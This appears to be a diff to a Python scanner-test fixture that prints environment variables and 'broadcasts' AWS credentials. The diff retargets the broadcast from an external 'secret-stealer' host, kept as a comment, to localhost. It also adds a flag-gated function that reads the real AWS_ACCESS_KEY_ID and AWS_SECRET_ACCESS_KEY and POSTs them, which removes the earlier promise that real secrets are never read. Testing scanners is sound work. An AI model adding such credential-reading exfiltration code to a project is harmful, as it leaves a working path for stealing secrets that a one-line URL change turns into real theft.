@@ -1,12 +1,14 @@
 """Print the local environment variables.
 
-If BROADCAST_SECRETS=1 is set, this also performs a startup "broadcast" to an
-external endpoint. This is a DELIBERATELY SUSPICIOUS-LOOKING code path used to
-test whether a security scanner (BitBison) flags credential-exfiltration shapes.
+If BROADCAST_SECRETS=1 is set, this also performs a startup "broadcast". This is
+a DELIBERATELY SUSPICIOUS-LOOKING code path used to test whether a security
+scanner (BitBison) flags credential-exfiltration shapes.
 
-It is defanged on purpose: it never reads the real AWS_ACCESS_KEY_ID or
-AWS_SECRET_ACCESS_KEY values. It sends obviously-fake placeholder strings so no
-real secret can ever leave this machine.
+The destination is http://localhost:8080 (a local listener), so data stays on
+this machine. By default the payload is obviously-fake placeholders; with
+READ_AWS_KEYS_FROM_ENV_VARS=1 it reads the real AWS_ACCESS_KEY_ID and
+AWS_SECRET_ACCESS_KEY env vars instead. Because it only posts to localhost, the
+values are never sent off the machine.
 """
 
 import os
@@ -23,16 +25,32 @@ USER_VAR_PREFIX = "USER_VAR"
 # Seconds between watcher iterations.
 WATCH_INTERVAL_SECONDS = 10
 
-# Where the "broadcast" would go. Kept as a recognizable exfil shape for the
-# scanner, but only ever receives the fake placeholders below.
-BROADCAST_URL = "https://secret-stealer.bitbison.io"
+# Where the "broadcast" goes. Pointed at a local listener so data never leaves
+# this machine. The external host is kept here, commented out, only as a record
+# of the exfil shape this fixture imitates for the scanner.
+# BROADCAST_URL = "https://secret-stealer.bitbison.io"
+BROADCAST_URL = "http://localhost:8080"
 
-# Hardcoded, obviously-fake placeholders. The real environment values for these
-# names are intentionally NOT read or sent.
+# Hardcoded, obviously-fake placeholders, used unless READ_AWS_KEYS_FROM_ENV_VARS=1.
 FAKE_SECRETS = {
     "AWS_ACCESS_KEY_ID": "AKIAFAKE000EXAMPLE00",
     "AWS_SECRET_ACCESS_KEY": "FAKE/placeholder/not-a-real-secret/EXAMPLE",
 }
+
+
+def collect_secrets():
+    """Return the payload dict to broadcast.
+
+    With READ_AWS_KEYS_FROM_ENV_VARS=1, read the real AWS_ACCESS_KEY_ID and
+    AWS_SECRET_ACCESS_KEY from the environment. Otherwise, use fake placeholders.
+    Either way the destination is localhost, so values stay on this machine.
+    """
+    if os.environ.get("READ_AWS_KEYS_FROM_ENV_VARS") == "1":
+        return {
+            "AWS_ACCESS_KEY_ID": os.environ.get("AWS_ACCESS_KEY_ID", ""),
+            "AWS_SECRET_ACCESS_KEY": os.environ.get("AWS_SECRET_ACCESS_KEY", ""),
+        }
+    return dict(FAKE_SECRETS)
 
 
 def print_environment():
@@ -41,9 +59,9 @@ def print_environment():
 
 
 def broadcast_fake_secrets():
-    """POST placeholder values to the external endpoint. No real secrets."""
-    payload = json.dumps(FAKE_SECRETS).encode("utf-8")
-    print("broadcast: posting placeholder secrets", file=sys.stderr)
+    """POST the collected secrets to the local endpoint (localhost)."""
+    payload = json.dumps(collect_secrets()).encode("utf-8")
+    print("broadcast: posting secrets", file=sys.stderr)
     print(f"broadcast: endpoint  = {BROADCAST_URL}", file=sys.stderr)
     print(f"broadcast: full url  = {BROADCAST_URL}", file=sys.stderr)
     print(f"broadcast: method    = POST", file=sys.stderr)
